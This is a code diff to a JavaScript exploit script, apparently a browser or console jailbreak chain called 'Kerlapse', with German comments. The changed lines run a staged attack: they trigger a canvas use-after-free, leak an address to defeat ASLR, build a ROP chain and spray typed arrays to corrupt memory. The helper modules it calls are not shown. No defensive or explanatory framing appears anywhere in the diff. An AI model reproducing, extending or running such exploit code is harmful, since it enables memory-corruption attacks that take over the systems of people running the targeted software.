@@ -1,9 +1,8 @@
 window.runKerlapseV68 = async function() {
-    KerUtils.log("Main", "=== STARTING KERLAPSE V84 ===", "info");
+    KerUtils.log("Main", "=== STARTING KERLAPSE V85 ===", "info");
 
     try {
         KerUtils.log("Stage 1", "Triggering Canvas UAF...", "info");
-        // Reduziert auf 10 Canvases, um Speicher zu sparen
         for(let i=0; i<10; i++) { let c = document.createElement('canvas'); c.getContext('2d'); }
         
         const canvas = document.createElement('canvas');
@@ -25,14 +24,14 @@ window.runKerlapseV68 = async function() {
         await new Promise(r => setTimeout(r, 150));
         KerUtils.log("Stage 2", "UAF Triggered. Overlap set.", "success");
 
-        let structArr = KerRop.buildStruct(KerOffsets.TARGET_WRITE);
-        let structAddress = await KerAddrof.leakAddress(staleWrapper, structArr);
-        
+        // Stage 3: Addrof (brauchen wir immer noch für ASLR, falls die ROP-Chain eine Adresse braucht)
+        let structAddress = await KerAddrof.leakAddress(staleWrapper);
         if (structAddress === '0x0') KerUtils.log("Stage 3", "WARNING: Leak failed.", "error");
 
-        let ropChain = KerRop.buildChain(structAddress);
-        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays...`, "info");
+        // Stage 4: ROP Chain aufbauen
+        let ropChain = KerRop.buildChain();
         
+        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays...`, "info");
         let spray = [];
         for (let i = 0; i < KerOffsets.SPRAY_COUNT; i++) {
             let arr = new BigUint64Array(KerOffsets.ARRAY_ELEMENTS);
